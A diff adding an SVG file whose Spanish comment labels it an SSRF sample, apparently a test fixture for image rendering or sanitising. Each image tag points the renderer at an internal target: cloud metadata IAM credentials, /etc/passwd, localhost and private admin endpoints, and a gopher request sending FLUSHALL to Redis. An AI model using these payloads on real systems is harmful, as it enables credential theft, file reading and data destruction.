@@ -1,0 +1,15 @@
+<!-- SSRF: imágenes que hacen que quien dibuja el SVG pida direcciones internas y los metadatos de la nube -->
+<svg xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink" width="40" height="20" viewBox="0 0 40 20">
+<rect id="dibujo" width="40" height="20" fill="#2f5d46"/>
+<image href="http://169.254.169.254/latest/meta-data/iam/security-credentials/" width="1" height="1"/>
+<image xlink:href="http://localhost:5499/api/users" width="1" height="1"/>
+<image xlink:href="http://127.0.0.1:22/" width="1" height="1"/>
+<image href="http://[::1]:6379/" width="1" height="1"/>
+<image href="http://10.0.0.1/admin" width="1" height="1"/>
+<image href="//192.168.1.1/" width="1" height="1"/>
+<image href="file:///etc/passwd" width="1" height="1"/>
+<image href="\\servidor\compartido\a.png" width="1" height="1"/>
+<image href="gopher://127.0.0.1:6379/_FLUSHALL" width="1" height="1"/>
+<image href="ftp://10.0.0.1/a.png" width="1" height="1"/>
+<image href="jar:http://10.0.0.1/a.jar!/a.png" width="1" height="1"/>
+</svg>
